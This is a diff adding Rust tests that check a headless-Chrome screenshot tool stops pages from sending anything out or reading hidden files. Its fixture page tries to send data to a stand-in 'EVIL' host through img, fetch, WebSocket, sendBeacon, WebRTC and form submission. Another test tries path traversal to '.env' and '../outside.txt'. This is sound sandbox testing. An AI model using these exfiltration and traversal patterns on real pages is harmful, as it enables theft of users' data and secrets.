@@ -1,0 +1,145 @@
+//! Screenshots in a real Chrome: pages show up, and nothing leaves the machine.
+
+use std::io::{Read, Write};
+use std::net::{TcpListener, UdpSocket};
+use std::sync::atomic::{AtomicUsize, Ordering};
+use std::sync::{Arc, Mutex};
+
+use karta_gateway::screenshot::{Page, take, take_logged};
+
+fn no_chrome() -> bool {
+    let missing = karta_tools::find_browser().is_none();
+    if missing {
+        assert!(std::env::var_os("KARTA_REQUIRE_BROWSER").is_none(), "a browser must be installed here");
+        eprintln!("skipped: no Chrome");
+    }
+    missing
+}
+
+/// Answers `/` with a page and everything else with "ok", and records every request line.
+struct Server {
+    port: u16,
+    seen: Arc<Mutex<Vec<String>>>,
+}
+
+impl Server {
+    fn start(page: String) -> Self {
+        let l = TcpListener::bind("127.0.0.1:0").unwrap();
+        let port = l.local_addr().unwrap().port();
+        let seen: Arc<Mutex<Vec<String>>> = Arc::default();
+        let log = seen.clone();
+        std::thread::spawn(move || {
+            for mut c in l.incoming().flatten() {
+                let (page, log) = (page.clone(), log.clone());
+                // Chrome also opens connections it doesn't use yet.
+                std::thread::spawn(move || {
+                    let mut buf = [0; 8192];
+                    let n = c.read(&mut buf).unwrap_or(0);
+                    let text = String::from_utf8_lossy(&buf[..n]);
+                    let Some(line) = text.lines().next() else { return };
+                    log.lock().unwrap().push(line.to_string());
+                    let body = if line.starts_with("GET / ") { page.as_str() } else { "ok" };
+                    let _ = write!(
+                        c,
+                        "HTTP/1.1 200 OK\r\nContent-Type: text/html\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{body}",
+                        body.len()
+                    );
+                });
+            }
+        });
+        Self { port, seen }
+    }
+    fn requests(&self) -> Vec<String> {
+        self.seen.lock().unwrap().clone()
+    }
+    fn host(&self) -> String {
+        format!("127.0.0.1:{}", self.port)
+    }
+}
+
+/// Counts UDP packets, as a STUN server would get from WebRTC.
+fn udp_watcher() -> (u16, Arc<AtomicUsize>) {
+    let s = UdpSocket::bind("127.0.0.1:0").unwrap();
+    let port = s.local_addr().unwrap().port();
+    let seen = Arc::new(AtomicUsize::new(0));
+    let count = seen.clone();
+    std::thread::spawn(move || {
+        while s.recv_from(&mut [0; 1500]).is_ok() {
+            count.fetch_add(1, Ordering::SeqCst);
+        }
+    });
+    (port, seen)
+}
+
+const LEAKY: &str = r#"<!doctype html><link rel=stylesheet href="http://EVIL/css"><img src="http://EVIL/img?d=secret">
+<iframe src="http://EVIL/frame"></iframe><script src="http://EVIL/js"></script>
+<script>fetch("http://EVIL/fetch", {mode: "no-cors"}); new WebSocket("ws://EVIL/ws"); navigator.sendBeacon("http://EVIL/b", "x");
+const c = new RTCPeerConnection({iceServers: [{urls: "stun:127.0.0.1:UDP"}]}); c.createDataChannel("x");
+c.createOffer().then(o => c.setLocalDescription(o));</script>
+<form action="http://EVIL/form" id=f></form><script>setTimeout(() => f.submit(), 500)</script><h1>Report</h1>"#;
+
+fn leaky(evil: &Server, udp: u16) -> String {
+    LEAKY.replace("EVIL", &evil.host()).replace("UDP", &udp.to_string())
+}
+
+#[tokio::test]
+async fn a_file_cannot_send_anything_out() {
+    if no_chrome() {
+        return;
+    }
+    let evil = Server::start(String::new());
+    let (udp, packets) = udp_watcher();
+    let dir = tempfile::tempdir().unwrap();
+    let file = dir.path().join("my report.html");
+    std::fs::write(&file, leaky(&evil, udp)).unwrap();
+    let shot = take(Page::File(&file)).await.unwrap();
+    assert!(shot.png.starts_with(b"\x89PNG"));
+    assert_eq!((evil.requests(), packets.load(Ordering::SeqCst)), (vec![], 0));
+    assert_eq!(shot.blocked, vec![evil.host()]);
+}
+
+#[tokio::test]
+async fn an_app_cannot_send_anything_out() {
+    if no_chrome() {
+        return;
+    }
+    let evil = Server::start(String::new());
+    let (udp, packets) = udp_watcher();
+    let app = Server::start(leaky(&evil, udp));
+    let shot = take(Page::Port(app.port)).await.unwrap();
+    assert!(shot.png.starts_with(b"\x89PNG"));
+    assert!(app.requests().iter().any(|r| r.starts_with("GET / ")));
+    assert_eq!((evil.requests(), packets.load(Ordering::SeqCst)), (vec![], 0));
+    assert_eq!(shot.blocked, vec![evil.host()]);
+}
+
+#[tokio::test]
+async fn a_page_loads_its_own_files_but_not_hidden_ones() {
+    if no_chrome() {
+        return;
+    }
+    let dir = tempfile::tempdir().unwrap();
+    let site = dir.path().join("site");
+    std::fs::create_dir(&site).unwrap();
+    std::fs::write(dir.path().join("outside.txt"), "secret").unwrap();
+    std::fs::write(site.join(".env"), "KEY=secret").unwrap();
+    std::fs::write(site.join("my pic.svg"), "<svg xmlns='http://www.w3.org/2000/svg'/>").unwrap();
+    std::fs::write(site.join("style.css"), "h1 { color: red }").unwrap();
+    std::os::unix::fs::symlink(dir.path().join("outside.txt"), site.join("link.txt")).unwrap();
+    let index = site.join("index.html");
+    std::fs::write(
+        &index,
+        r#"<!doctype html><link rel=stylesheet href=style.css><img src="my pic.svg"><script>
+        for (const p of [".env", "../outside.txt", "..%2foutside.txt", "link.txt"]) fetch(p)</script><h1>Hi</h1>"#,
+    )
+    .unwrap();
+    let (shot, served) = take_logged(Page::File(&index)).await.unwrap();
+    for wanted in ["200 /index.html", "200 /my pic.svg", "200 /style.css"] {
+        assert!(served.iter().any(|l| l == wanted), "{wanted}: {served:?}");
+    }
+    for refused in [".env", "outside", "link.txt"] {
+        assert!(served.iter().any(|l| l.contains(refused)), "never tried {refused}: {served:?}");
+        assert!(!served.iter().any(|l| l.contains(refused) && l.starts_with("200")), "{served:?}");
+    }
+    assert!(shot.blocked.is_empty(), "{:?}", shot.blocked); // Chrome's own traffic must not show up
+}
